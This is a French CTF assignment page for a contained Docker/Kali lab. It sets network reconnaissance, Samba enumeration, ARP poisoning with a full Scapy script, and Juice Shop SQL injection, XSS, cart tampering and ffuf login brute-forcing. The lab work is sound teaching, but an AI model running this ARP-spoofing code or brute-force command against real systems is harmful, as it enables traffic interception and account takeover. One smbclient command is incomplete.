@@ -1,0 +1,443 @@
+<!doctype html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <title>CTF — Sujet</title>
+  <style>
+@page {
+  size: A4;
+  margin: 18mm 16mm 18mm 16mm;
+}
+
+* { box-sizing: border-box; }
+
+body {
+  margin: 0;
+  color: #37352f;
+  font-family: Arial, Helvetica, sans-serif;
+  font-size: 12pt;
+  line-height: 1.55;
+}
+
+.page {
+  max-width: 760px;
+  margin: 0 auto;
+}
+
+h1 {
+  margin: 0 0 12px;
+  font-size: 25.5pt;
+  line-height: 1.15;
+  letter-spacing: -0.02em;
+}
+
+h2 {
+  margin: 30px 0 8px;
+  padding-top: 14px;
+  border-top: 1px solid #dededb;
+  font-size: 18pt;
+  line-height: 1.25;
+  break-after: avoid;
+}
+
+h3 {
+  margin: 22px 0 6px;
+  font-size: 14pt;
+  line-height: 1.3;
+  break-after: avoid;
+}
+
+h4 {
+  margin: 18px 0 5px;
+  font-size: 11.5pt;
+  break-after: avoid;
+}
+
+p { margin: 7px 0; }
+
+ul, ol {
+  margin: 8px 0 10px;
+  padding-left: 26px;
+}
+
+li { margin: 4px 0; }
+
+code {
+  font-family: "DejaVu Sans Mono", "Courier New", monospace;
+  font-size: 0.86em;
+  background: #f5f4f1;
+  border: 1px solid #e5e5e2;
+  border-radius: 4px;
+  padding: 1px 4px;
+  white-space: normal;
+  overflow-wrap: anywhere;
+}
+
+pre {
+  margin: 10px 0 14px;
+  padding: 11px 13px;
+  background: #f5f4f1;
+  border: 1px solid #dededb;
+  border-radius: 7px;
+  overflow: hidden;
+  break-inside: avoid;
+}
+
+pre code {
+  display: block;
+  padding: 0;
+  border: 0;
+  background: transparent;
+  white-space: pre-wrap;
+  overflow-wrap: anywhere;
+  font-size: 8.7pt;
+  line-height: 1.45;
+}
+
+table {
+  width: 100%;
+  margin: 12px 0 16px;
+  border-collapse: collapse;
+  font-size: 10pt;
+  break-inside: avoid;
+}
+
+th, td {
+  border: 1px solid #dededb;
+  padding: 7px 8px;
+  text-align: left;
+  vertical-align: top;
+}
+
+thead th {
+  background: #f5f4f1;
+  font-weight: 700;
+}
+
+tbody tr:nth-child(even) {
+  background: #fcfcfb;
+}
+
+hr {
+  margin: 26px 0;
+  border: 0;
+  border-top: 1px solid #dededb;
+}
+
+.tag {
+  display: inline-block;
+  margin-bottom: 12px;
+  padding: 2px 9px;
+  border-radius: 5px;
+  background: #fbecea;
+  color: #b4584e;
+  font-size: 9pt;
+  font-weight: 700;
+}
+
+.tag.corrige {
+  background: #e9f6ee;
+  color: #2f8f5b;
+}
+
+.lede {
+  margin: 0 0 16px;
+  color: #787774;
+  font-size: 12.75pt;
+}
+
+.callout {
+  margin: 13px 0;
+  padding: 10px 13px;
+  border-left: 4px solid #4a4a4a;
+  border-radius: 0 7px 7px 0;
+  background: #f7f7f5;
+  break-inside: avoid;
+}
+
+.callout.warn {
+  border-color: #c9881f;
+  background: #fbf6ea;
+}
+
+.callout.info {
+  border-color: #3f6ea5;
+  background: #eef4fb;
+}
+
+.callout.ok {
+  border-color: #2f8f5b;
+  background: #f0f8f3;
+}
+
+.callout strong {
+  display: block;
+  margin-bottom: 3px;
+  font-size: 9pt;
+  text-transform: uppercase;
+  letter-spacing: 0.04em;
+}
+
+.footer {
+  margin-top: 35px;
+  padding-top: 12px;
+  border-top: 1px solid #dededb;
+  color: #787774;
+  font-size: 9pt;
+}
+
+a { color: #3b6db5; text-decoration: none; }
+</style>
+</head>
+<body>
+  <main class="page">
+    <span class="tag ">SUJET</span>
+    <h1>CTF — Reconnaissance, ARP poisoning et attaques web</h1>
+<h2>Périmètre</h2>
+<p>Ce CTF s'exécute uniquement dans la VM Kali et dans les réseaux Docker du laboratoire.</p>
+<p>Adresses autorisées :</p>
+<ul>
+<li><code>172.23.0.0/24</code> : DMZ ;</li>
+<li><code>172.24.0.0/24</code> : LAN ;</li>
+<li><code>10.99.0.0/24</code> : réseau ARP ;</li>
+<li><code>127.0.0.1:3001</code> : OWASP Juice Shop.</li>
+</ul>
+<p>Ne lance aucune commande contre une adresse publique, le réseau de l'école ou une machine tierce.</p>
+<h2>Architecture requise</h2>
+<p>La configuration de base doit être complétée par <code>docker-compose.ctf.yml</code>.</p>
+<p>Cette surcharge :</p>
+<ul>
+<li>rend les réseaux <code>enum21</code>, <code>enum22</code> et <code>lan</code> accessibles depuis Kali ;</li>
+<li>ajoute les hôtes factices <code>.10</code>, <code>.11</code> et <code>.14</code> sur la DMZ ;</li>
+<li>construit <code>host-m</code> avec Python, Scapy et la capacité <code>NET_RAW</code>.</li>
+</ul>
+<p>Depuis la racine du dépôt :</p>
+<pre><code class="language-sh"># 1) Vérifie la configuration fusionnée (optionnel mais recommandé)
+# 1) Construit et démarre le labo
+docker compose \
+  -f docker-compose.yml \
+  -f docker-compose.ctf.yml \
+  up -d --build
+
+# 2) Affiche l'état des conteneurs (optionnel)
+docker ps
+</code></pre>
+
+<p>si erreur lors du démarrage du labo :</p>
+<pre><code class="language-sh">
+cat > .env <<'EOF'
+ENUM21_SUBNET=172.23.0.0/24
+DMZ_HOST_10_IP=172.23.0.10
+DMZ_HOST_11_IP=172.23.0.11
+REDIS_IP=172.23.0.13
+DMZ_HOST_14_IP=172.23.0.14
+
+ENUM22_SUBNET=172.24.0.0/24
+MYSQL_IP=172.24.0.12
+SAMBA_IP=172.24.0.13
+SNMP_IP=172.24.0.14
+APACHE_IP=172.24.0.15
+
+LAN_SUBNET=10.99.0.0/24
+LAN_HOST_A_IP=10.99.0.5
+LAN_HOST_B_IP=10.99.0.6
+LAN_HOST_M_IP=10.99.0.105
+EOF
+</code></pre>
+<hr />
+<h1>PHASE 1 — Reconnaissance et énumération réseau</h1>
+<h2>Objectif</h2>
+<p>Construire une carte des hôtes et des services de la DMZ et du LAN, puis récupérer le Flag 1 depuis Samba.</p>
+<h2>1a — Découverte des hôtes</h2>
+<p>Exécute :</p>
+<pre><code class="language-sh">sudo nmap -sn 172.23.0.0/24
+sudo nmap -sn 172.24.0.0/24
+</code></pre>
+<p>Résultat attendu :</p>
+<ul>
+<li>la passerelle <code>.1</code> de chaque réseau est une interface de Kali ;</li>
+<li>les adresses <code>.10</code>, <code>.11</code>, <code>.13</code> et <code>.14</code> répondent sur la DMZ ;</li>
+<li>les adresses <code>.12</code>, <code>.13</code> et <code>.14</code> répondent sur le LAN.</li>
+</ul>
+<p>La passerelle <code>.1</code> n'est pas un serveur ACME. Docker utilise l'interface de Kali comme passerelle pour le bridge. C'est pourquoi Nmap voit <code>.1</code>.</p>
+<h2>1b — Scan des ports et services</h2>
+<pre><code class="language-sh">nmap -sV 172.23.0.10,11,13,14
+nmap -sV 172.24.0.12,13,14
+nmap -sV -p6379 172.23.0.13
+sudo nmap -sU -sV -p161 172.24.0.14
+</code></pre>
+<p>> Quels services et quels ports sont exposés ?</p>
+<h2>1c — Énumération Samba</h2>
+<p>Liste les partages en invité :</p>
+<pre><code class="language-sh">smbclient -L //172.24.0.13 -U '%' -N
+</code></pre>
+<p>Accède au partage public :</p>
+<pre><code class="language-sh">smbclient //172.24.0.13/public -U '%' -N -c
+</code></pre>
+<h2>Validation du Flag 1</h2>
+<p>> Le Flag 1 est caché quelque part dans l'exercice :</p>
+
+<hr />
+<h1>PHASE 2 — Task 1 : empoisonnement du cache ARP</h1>
+<h2>Objectif</h2>
+<p>Afficher l'adresse Mac de Host M a coté de l'adresse IP de Host A</p>
+<h2>2a — Vérifier les adresses</h2>
+<p>Entre dans Host M :</p>
+<pre><code class="language-sh">docker exec -ti secu-host-m-1 /bin/sh
+</code></pre>
+<p>Dans le shell de Host M, récupère sa MAC :</p>
+<pre><code class="language-sh">cat /sys/class/net/eth0/address
+</code></pre>
+<p>Entre ensuite dans Host A depuis un deuxième terminal Kali :</p>
+<pre><code class="language-sh">docker exec -ti secu-host-a-1 /bin/sh
+</code></pre>
+<p>Dans le shell de Host A, affiche la table ARP avant l'attaque :</p>
+<pre><code class="language-sh">arp -n
+</code></pre>
+<h2>2b — Lancer la réponse ARP forgée</h2>
+<p>Retourne dans le shell de Host M.</p>
+<p>Lance le script Scapy fourni dans le conteneur :</p>
+<pre><code class="language-sh">python3 /app/arp_poison.py \
+  --interface eth0 \
+  --target-ip 10.99.0.5 \
+  --spoof-ip 10.99.0.6 \
+  --count 5
+</code></pre>
+<p>Script complet :</p>
+<pre><code class="language-python">#!/usr/bin/env python3
+
+import argparse
+
+from scapy.all import ARP, Ether, get_if_hwaddr, sendp, srp
+
+
+def discover_mac(interface: str, target_ip: str) -&gt; str:
+    answered, _ = srp(
+        Ether(dst=&quot;ff:ff:ff:ff:ff:ff&quot;) / ARP(pdst=target_ip),
+        iface=interface,
+        timeout=2,
+        verbose=False,
+    )
+
+    if not answered:
+        raise RuntimeError(f&quot;Impossible de découvrir la MAC de {target_ip}&quot;)
+
+    return answered[0][1].hwsrc
+
+
+def main() -&gt; None:
+    parser = argparse.ArgumentParser(
+        description=&quot;Task 1 SEED : empoisonnement ARP sur Host A&quot;
+    )
+    parser.add_argument(&quot;--interface&quot;, default=&quot;eth0&quot;)
+    parser.add_argument(&quot;--target-ip&quot;, default=&quot;10.99.0.5&quot;)
+    parser.add_argument(&quot;--spoof-ip&quot;, default=&quot;10.99.0.6&quot;)
+    parser.add_argument(&quot;--count&quot;, type=int, default=5)
+    args = parser.parse_args()
+
+    attacker_mac = get_if_hwaddr(args.interface)
+    target_mac = discover_mac(args.interface, args.target_ip)
+
+    packet = (
+        Ether(src=attacker_mac, dst=target_mac)
+        / ARP(
+            op=2,
+            hwsrc=attacker_mac,
+            psrc=args.spoof_ip,
+            hwdst=target_mac,
+            pdst=args.target_ip,
+        )
+    )
+
+    sendp(
+        packet,
+        iface=args.interface,
+        count=args.count,
+        inter=0.2,
+        verbose=True,
+    )
+
+    print(f&quot;MAC Host M ({args.interface}) : {attacker_mac}&quot;)
+    print(f&quot;MAC Host A ({args.target_ip}) : {target_mac}&quot;)
+    print(
+        f&quot;{args.count} réponses ARP envoyées : &quot;
+        f&quot;{args.spoof_ip} -&gt; {attacker_mac} pour {args.target_ip}&quot;
+    )
+
+
+if __name__ == &quot;__main__&quot;:
+    main()
+</code></pre>
+<h2>2c — Validation</h2>
+<p>Dans le shell de Host A, affiche à nouveau la table ARP :</p>
+<pre><code class="language-sh">arp -n
+</code></pre>
+<p>La ligne attendue est de la forme :</p>
+<pre><code class="language-text">(10.99.0.6) at de:e4:14:e4:48:48 [ether]  on eth0
+(10.99.0.105) at de:e4:14:e4:48:48 [ether]  on eth0
+</code></pre>
+<h2>Validation du Flag 2</h2>
+<p>L'exercice est accepté uniquement si :</p>
+<ol>
+<li>la MAC affichée par Host M est identique à la MAC affichée dans la ligne <code>10.99.0.6</code> de Host A ;</li>
+<li>la ligne correspond à <code>10.99.0.6</code> ;</li>
+<li>l'étudiant fournit les sorties avant/après ;</li>
+</ol>
+
+<hr />
+<h1>PHASE 3 — OWASP Juice Shop</h1>
+<h2>Préparation</h2>
+<p>Ouvre :</p>
+<pre><code class="language-text">http://127.0.0.1:3001
+</code></pre>
+<p>Configure Burp Suite pour intercepter le trafic du navigateur.</p>
+<p>Dans toutes les requêtes de cette phase :</p>
+<ul>
+<li>conserve les headers de la requête capturée ;</li>
+<li>remplace uniquement le champ demandé ;</li>
+<li>envoie la requête depuis Burp Repeater.</li>
+</ul>
+<h2>3a — SQL injection : connexion administrateur</h2>
+<p>Dans la page <code>http://localhost:3001/#/login</code> connecte toi en tant qu'administrateur avec l'adresse email <code>admin@juice-sh.op</code> grace à la technique d'injection SQL (donc sans utiliser le mot de passe).</p>
+<h2>3b — XSS stockée via création de compte</h2>
+<h3>Requête à capturer</h3>
+<p>Crée un compte de test qui servira pour l'injection XSS.</p>
+<p>A l'aide de Burp, capture la requête de création de compte et modifie la pour y placer le payload XSS dans le champ <code>email</code></p>
+<p>Ensuite :</p>
+<ol>
+<li>connecte-toi en administrateur avec la requête SQL injection de la phase 3a ;</li>
+<li>ouvre <code>http://127.0.0.1:3001/#/administration</code> ;</li>
+<li>observe le déclenchement de <code>alert("xss")</code>.</li>
+</ol>
+<h2>3c — Logique métier : quantité négative</h2>
+<p>A l'aide de Burp, intercepte un requête d'ajout au panier et modifie la pour y placer une valeur négative.</p>
+<p>Regarde ensuite si ton panier affiche un total négatif.</p>
+<h2>3d — Force brute avec ffuf</h2>
+<p>Si le fichier <code>rockyou.txt</code> n'est pas décompressé :</p>
+<pre><code class="language-sh">sudo gunzip -k /usr/share/wordlists/rockyou.txt.gz
+</code></pre>
+<p>Pour evité que ffuf ne prenne pas trop de temps, ecrivez le bon mot de passe vers le debut du fichier.<code>admin123</code></p>
+<p>Exécute exactement :</p>
+<pre><code class="language-sh">ffuf -w /usr/share/wordlists/rockyou.txt \
+  -X POST \
+  -u http://127.0.0.1:3001/rest/user/login \
+  -H 'Content-Type: application/json' \
+  -d '{&quot;email&quot;:&quot;admin@juice-sh.op&quot;,&quot;password&quot;:&quot;FUZZ&quot;}' \
+  -mc 200 \
+  -fr 'Invalid email or password'
+</code></pre>
+<hr />
+<h1>Critères de remise</h1>
+<p>Pour chaque phase, l'étudiant remet :</p>
+<ol>
+<li>les commandes exécutées ;</li>
+<li>les sorties utiles ;</li>
+<li>les requêtes Burp modifiées ;</li>
+<li>les réponses HTTP ;</li>
+<li>les flags ;</li>
+<li>une explication courte de chaque mécanisme.</li>
+<li>une capture d'écran des résultats obtenus.</li>
+</ol>
+  </main>
+</body>
+</html>
